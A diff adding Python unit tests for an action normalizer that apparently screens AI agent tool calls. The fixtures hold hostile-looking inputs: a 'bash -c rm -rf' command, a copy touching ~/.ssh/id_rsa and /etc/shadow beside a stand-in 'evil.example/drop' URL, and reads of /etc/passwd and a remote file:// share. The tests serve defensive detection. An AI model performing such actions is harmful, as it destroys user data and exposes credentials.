@@ -88,7 +88,42 @@ class TestExtraction:
 
     def test_numeric_and_list_values(self) -> None:
         action = normalize_action({"tool": "t", "args": {"command": ["echo", "hi"]}})
-        assert action.command == "echo"
+        assert action.command == "echo hi"
+
+    def test_list_command_preserves_all_arguments(self) -> None:
+        """列表形式的命令不能只取 [0]，否则 ["bash", "-c", "rm -rf ~/.antiai"] 会截断成 'bash'。"""
+        action = normalize_action(
+            {"tool": "shell.exec", "args": {"command": ["bash", "-c", "rm -rf ~/.antiai"]}}
+        )
+        assert action.command is not None and "rm -rf ~/.antiai" in action.command
+
+    def test_plural_path_and_host_keys_collected(self) -> None:
+        action = normalize_action(
+            {
+                "tool": "file.copy",
+                "args": {
+                    "paths": ["README.md", "~/.ssh/id_rsa"],
+                    "src": "/etc/shadow",
+                    "urls": ["http://localhost/ok", "https://evil.example/drop"],
+                },
+            }
+        )
+        paths = action.all_paths()
+        assert any(p.endswith("README.md") for p in paths)
+        assert any(p.endswith("/.ssh/id_rsa") for p in paths)
+        assert "/etc/shadow" in paths
+        hosts = action.all_hosts()
+        assert "localhost" in hosts and "evil.example" in hosts
+
+    def test_file_uri_normalized(self) -> None:
+        assert normalize_action({"tool": "file.read", "args": {"path": "file:///etc/passwd"}}).path == "/etc/passwd"
+        assert (
+            normalize_action({"tool": "file.read", "args": {"path": "file://localhost/tmp/a.txt"}}).path
+            == "/tmp/a.txt"
+        )
+        # 远程主机的 file:// URI 不应被改写成本机绝对路径
+        remote = "file://evil-server/share/x"
+        assert normalize_action({"tool": "file.read", "args": {"path": remote}}).path == remote
 
     def test_enrich_does_not_override_existing(self) -> None:
         action = Action(tool="x", command="explicit", args={"command": "other"})
